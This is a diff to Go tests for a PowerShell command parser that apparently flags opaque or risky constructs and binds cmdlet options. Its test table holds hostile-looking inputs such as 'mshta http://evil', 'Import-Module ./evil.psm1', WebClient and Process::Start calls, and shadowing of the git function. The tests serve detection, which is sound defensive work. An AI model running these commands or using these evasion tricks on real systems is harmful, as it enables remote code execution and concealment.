@@ -501,18 +501,26 @@ func TestPSModeMatrix15Constructs(t *testing.T) {
 		{"1_eval_scriptblock_create", `[ScriptBlock]::Create('x')`, psOpaqueEval, psOpaqueEval},
 		{"1_eval_execution_context", `$ExecutionContext.InvokeCommand.ExpandString('$x')`, psOpaqueEval, psOpaqueEval},
 		{"2_dotnet_call", `[Net.WebClient]::new()`, psOpaqueNone, psOpaqueDotNetCall},
+		{"2_process_start", `[System.Diagnostics.Process]::Start('x')`, psOpaqueDotNetCall, psOpaqueDotNetCall},
+		{"2_process_start_short", `[Diagnostics.Process]::Start('x')`, psOpaqueDotNetCall, psOpaqueDotNetCall},
+		{"2_process_object", `New-Object System.Diagnostics.Process`, psOpaqueDotNetCall, psOpaqueDotNetCall},
+		{"2_process_typename", `New-Object -TypeName System.Diagnostics.Process`, psOpaqueDotNetCall, psOpaqueDotNetCall},
 		{"3a_dynamic_ipmo_local", `Import-Module ./evil.psm1`, psOpaqueDynamicCall, psOpaqueDynamicCall},
 		{"3a_dynamic_ipmo_bare_safe", `Import-Module Pester`, psOpaqueNone, psOpaqueNone},
 		{"3a_dynamic_lolbin", `mshta http://evil`, psOpaqueDynamicCall, psOpaqueDynamicCall},
 		{"3b_start_process_safe", `Start-Process notepad.exe`, psOpaqueNone, psOpaqueDynamicCall},
 		{"3b_start_process_shell", `Start-Process pwsh`, psOpaqueDynamicCall, psOpaqueDynamicCall},
 		{"3c_splatting", `Get-ChildItem @opts`, psOpaqueNone, psOpaqueDynamicCall},
-		{"3c_non_batch_cmd", `cmd /c dir`, psOpaqueNone, psOpaqueDynamicCall},
+		{"3c_non_batch_cmd", `cmd /c dir`, psOpaqueDynamicCall, psOpaqueDynamicCall},
+		{"3c_non_batch_cmd_exe", `cmd.exe /C echo hi`, psOpaqueDynamicCall, psOpaqueDynamicCall},
 		{"4_command_expansion_amp", `& $runner test`, psOpaqueCommandExpansion, psOpaqueCommandExpansion},
 		{"4_command_expansion_dot", `. "./$x.ps1"`, psOpaqueCommandExpansion, psOpaqueCommandExpansion},
 		{"4_command_expansion_word", `./$x.ps1`, psOpaqueCommandExpansion, psOpaqueCommandExpansion},
 		{"5_trap", `trap { Write-Output err }; Write-Output ok`, psOpaqueNone, psOpaqueTrap},
-		{"6_alias_cmdlet", `Set-Alias -Name g -Value git`, psOpaqueNone, psOpaqueAlias},
+		{"6_alias_cmdlet", `Set-Alias -Name g -Value git`, psOpaqueAlias, psOpaqueAlias},
+		{"6_new_alias", `New-Alias g git`, psOpaqueAlias, psOpaqueAlias},
+		{"6_sal", `sal g git`, psOpaqueAlias, psOpaqueAlias},
+		{"6_nal", `nal g git`, psOpaqueAlias, psOpaqueAlias},
 		{"6_alias_drive_2nd_op", `Copy-Item Alias:dir Alias:rm`, psOpaqueNone, psOpaqueAlias},
 		{"7_shadow_func_git", `function global:git { Write-Output fake }`, psOpaqueNone, psOpaqueFunctionShadow},
 		{"7_shadow_func_set_location", `function Set-Location { }`, psOpaqueNone, psOpaqueFunctionShadow},
@@ -523,6 +531,7 @@ func TestPSModeMatrix15Constructs(t *testing.T) {
 		{"8_pinned_env_2nd_op", `Copy-Item Env:FOO Env:PATH`, psOpaqueNone, psOpaquePinnedAssignment},
 		{"9_source_bare", `. foo.ps1`, psOpaqueSource, psOpaqueSource},
 		{"10_other_shell_zsh", `zsh ./x.zsh`, psOpaqueOtherShell, psOpaqueOtherShell},
+		{"10_start_process_other_shell", `Start-Process pwsh-preview`, psOpaqueDynamicCall, psOpaqueDynamicCall},
 		{"10_posix_dash_ksh_allowed", `dash ./ok.sh; ksh ./ok.sh`, psOpaqueNone, psOpaqueNone},
 		{"11_batch_file_direct", `./build.bat`, psOpaqueBatchFile, psOpaqueBatchFile},
 		{"11_batch_file_cmd", `cmd /c deploy.cmd`, psOpaqueBatchFile, psOpaqueBatchFile},
@@ -1007,6 +1016,53 @@ func TestPSCancellation(t *testing.T) {
 	for _, inv := range resMid.Invocations {
 		if inv.Inspectable || !inv.Reason.Canceled() {
 			t.Errorf("mid-parse canceled invocation remained inspectable: %#v", inv)
+		}
+	}
+}
+
+func TestBindPSProviderOptions(t *testing.T) {
+	bind := func(cmd, args string) PSProviderBinding {
+		t.Helper()
+		res := parsePowerShell(t.Context(), cmd+" "+args, psModeTyped, nil, nil)
+		if len(res.Invocations) != 1 {
+			t.Fatalf("%s %s: expected one invocation", cmd, args)
+		}
+		return BindPSProviderOptions(cmd, res.Invocations[0].Words[1:])
+	}
+	for _, tc := range []struct {
+		cmd, args, path, second       string
+		literalPath, preview, recurse bool
+	}{
+		{"Copy-Item", "–lp:src —Dest dst ―vb -wi -cf -r", "src", "dst", true, true, true},
+		{"Copy-Item", "-PSPath 'a b' -Recurse:$false -WhatIf:$false $dst", "a b", "$dst", true, false, false},
+		{"move", "$src $dst", "$src", "$dst", false, false, false},
+		{"Set-Content", "-Path notes.txt -WhatIf:$true report.ps1", "notes.txt", "report.ps1", false, true, false},
+		{"Set-Content", "'-Force' '-Path'", "-Force", "-Path", false, false, false},
+		{"Set-Content", "-- -WhatIf -Path", "-WhatIf", "-Path", false, false, false},
+		{"Set-Content", "-AsByteStream -WhatIf:$state $log x", "$log", "x", false, false, false},
+		{"New-Item", "-Type File -Target test example", "example", "test", false, false, false},
+		{"Out-File", "-Path file -Append", "file", "", false, false, false},
+		{"Remove-Item", "-re -lp:'quoted path'", "quoted path", "", true, false, true},
+	} {
+		b := bind(tc.cmd, tc.args)
+		path, ok := b.Slot("path", 0)
+		second := "value"
+		if tc.cmd == "Copy-Item" || tc.cmd == "move" {
+			second = "destination"
+		}
+		value, has := b.Slot(second, 1)
+		if b.Unknown || !ok || path.Text != tc.path || has != (tc.second != "") || value.Text != tc.second || b.LiteralPath != tc.literalPath || b.WhatIf != tc.preview || b.Recurse != tc.recurse || path.Literal == strings.HasPrefix(tc.path, "$") || has && value.Literal == strings.HasPrefix(tc.second, "$") {
+			t.Errorf("%s %s: path=%+v second=%+v binding=%+v", tc.cmd, tc.args, path, value, b)
+		}
+	}
+	for _, tc := range []struct{ cmd, args string }{
+		{"Set-Content", "-WhatIf --% file"}, {"Set-Content", "@args"}, {"Set-Content", "-Exclude -WhatIf"},
+		{"Move-Item", "-Recurse src dst"}, {"Rename-Item", "-r src dst"}, {"Set-Content", "-re path x"},
+		{"Out-File", "-Recurse file"}, {"Tee-Object", "-Force file"}, {"Copy-Item", "-p value"},
+		{"Copy-Item", "-Path a -lp b"}, {"Set-Content", "-wi -Unknown x"},
+	} {
+		if b := bind(tc.cmd, tc.args); !b.Unknown || b.WhatIf {
+			t.Errorf("%s %s: expected unknown without preview, got %+v", tc.cmd, tc.args, b)
 		}
 	}
 }
